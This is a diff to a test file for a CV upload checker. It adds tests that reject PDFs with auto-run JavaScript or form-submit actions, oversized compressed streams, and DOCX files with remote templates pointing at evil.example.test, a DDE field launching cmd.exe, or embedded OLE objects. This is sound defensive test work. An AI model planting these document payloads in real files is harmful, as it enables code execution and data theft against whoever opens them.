@@ -1,6 +1,6 @@
 import { describe, expect, it } from "vitest";
 import { inspectCvFile } from "@/lib/file-check";
-import { doc, docx, pdf, zip } from "./helpers/files";
+import { doc, docx, pdf, pdfWithObjectStream, zip } from "./helpers/files";
 
 describe("inspectCvFile", () => {
   it("accepts a plain PDF", () => {
@@ -45,5 +45,31 @@ describe("inspectCvFile", () => {
 
   it("rejects tiny files", () => {
     expect(inspectCvFile(Buffer.from("%PDF-1.4"), "pdf").ok).toBe(false);
+  });
+
+  it("looks inside compressed PDF object streams, and refuses auto-submitting forms", () => {
+    expect(inspectCvFile(pdfWithObjectStream("1 0 obj << /Type /Catalog /Pages 2 0 R >> endobj"), "pdf").ok).toBe(true);
+    expect(inspectCvFile(pdfWithObjectStream("1 0 obj << /Type /Catalog /OpenAction << /S /JavaScript /JS (app.alert(1)) >> >> endobj"), "pdf").ok).toBe(false);
+    expect(inspectCvFile(pdfWithObjectStream("1 0 obj << /OpenAction << /S /SubmitForm /F (https://evil.example.test) >> >> endobj"), "pdf").ok).toBe(false);
+    // Links in a resume are fine.
+    expect(inspectCvFile(pdf("<< /A << /S /URI /URI (https://linkedin.com/in/test) >> >>"), "pdf").ok).toBe(true);
+  });
+
+  it("refuses a PDF whose streams would decompress past the budget", () => {
+    expect(inspectCvFile(pdfWithObjectStream(" ".repeat(30 * 1024 * 1024)), "pdf").ok).toBe(false);
+  });
+
+  const word = (parts: Record<string, string>) =>
+    zip({ "[Content_Types].xml": "<Types/>", "_rels/.rels": "<Relationships/>", "word/document.xml": "<w:document><w:body><w:p><w:r><w:t>SAP FICO, DDE experience</w:t></w:r></w:p></w:body></w:document>", ...parts }, { deflate: true });
+
+  it("reads compressed DOCX parts: refuses remote templates and DDE fields, allows ordinary links", () => {
+    expect(inspectCvFile(word({}), "docx")).toEqual({ ok: true, kind: "docx" });
+    const link = `<Relationships><Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://linkedin.com/in/test" TargetMode="External"/></Relationships>`;
+    expect(inspectCvFile(word({ "word/_rels/document.xml.rels": link }), "docx").ok).toBe(true);
+    const template = `<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example.test/t.dotm" TargetMode="External"/></Relationships>`;
+    expect(inspectCvFile(word({ "word/_rels/settings.xml.rels": template }), "docx").ok).toBe(false);
+    const dde = `<w:document><w:body><w:p><w:r><w:instrText> DDE</w:instrText></w:r><w:r><w:instrText>AUTO c:\\windows\\system32\\cmd.exe "/k calc"</w:instrText></w:r></w:p></w:body></w:document>`;
+    expect(inspectCvFile(word({ "word/document.xml": dde }), "docx").ok).toBe(false);
+    expect(inspectCvFile(word({ "word/embeddings/oleObject1.bin": "x" }), "docx").ok).toBe(false);
   });
 });
